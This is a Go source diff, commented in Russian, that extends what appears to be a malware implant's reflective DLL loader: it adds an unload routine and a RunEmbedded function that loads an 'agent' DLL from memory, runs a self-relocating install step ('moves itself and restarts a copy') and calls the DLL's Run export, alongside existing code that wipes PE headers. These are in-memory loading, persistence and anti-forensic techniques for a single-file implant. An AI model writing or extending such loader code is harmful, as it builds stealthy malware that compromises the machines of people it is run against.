@@ -10,6 +10,7 @@ import (
 	"encoding/binary"
 	"errors"
 	"fmt"
+	"runtime"
 	"strings"
 	"syscall"
 	"unsafe"
@@ -41,6 +42,7 @@ const (
 type mappedDLL struct {
 	base    uintptr
 	size    uintptr
+	entry   uintptr
 	name    string
 	exports map[string]uintptr
 }
@@ -88,7 +90,7 @@ func reflectLoad(data []byte) (*mappedDLL, error) {
 	if base == 0 {
 		return nil, errors.New("VirtualAlloc")
 	}
-	dll := &mappedDLL{base: base, size: uintptr(sizeOfImage), name: "reflect", exports: map[string]uintptr{}}
+	dll := &mappedDLL{base: base, size: uintptr(sizeOfImage), entry: uintptr(entry), name: "reflect", exports: map[string]uintptr{}}
 	success := false
 	defer func() {
 		if !success {
@@ -499,4 +501,50 @@ func wipeBase(base uintptr, size uint32) {
 		}
 		h[i] = 0
 	}
+}
+
+// reflectUnload — DllMain(DLL_PROCESS_DETACH) и VirtualFree базы.
+func reflectUnload(base uintptr) error {
+	for i := len(mapped) - 1; i >= 0; i-- {
+		d := mapped[i]
+		if d.base != base {
+			continue
+		}
+		if d.entry != 0 {
+			syscall.SyscallN(d.base+d.entry, d.base, 0, 0)
+		}
+		if r, _, _ := procVirtualFree.Call(base, 0, memRelease); r == 0 {
+			return fmt.Errorf("VirtualFree 0x%x", base)
+		}
+		mapped = append(mapped[:i], mapped[i+1:]...)
+		return nil
+	}
+	return fmt.Errorf("база 0x%x не найдена", base)
+}
+
+// RunEmbedded — однофайловый запуск: рефлективно грузит DLL агента из памяти и
+// вызывает Run. Конфиг рядом с носителем читается обычным LoadConfig.
+func RunEmbedded(data []byte) error {
+	cf, err := LoadConfig()
+	if err != nil {
+		return fmt.Errorf("config: %w", err)
+	}
+	if install(cf) {
+		return nil // перенос себя и перезапуск копии
+	}
+	dll, err := reflectLoad(data)
+	if err != nil {
+		return err
+	}
+	if addr, ok := dll.exports["Run"]; ok && addr != 0 {
+		runtime.LockOSThread()
+		r, _, _ := syscall.SyscallN(addr)
+		_ = r
+		return nil
+	}
+	if addr, ok := dll.exports["DllMain"]; ok && addr != 0 {
+		syscall.SyscallN(addr, 0, 1, 0) // DLL_PROCESS_ATTACH
+		return nil
+	}
+	return fmt.Errorf("нет экспорта Run")
 }
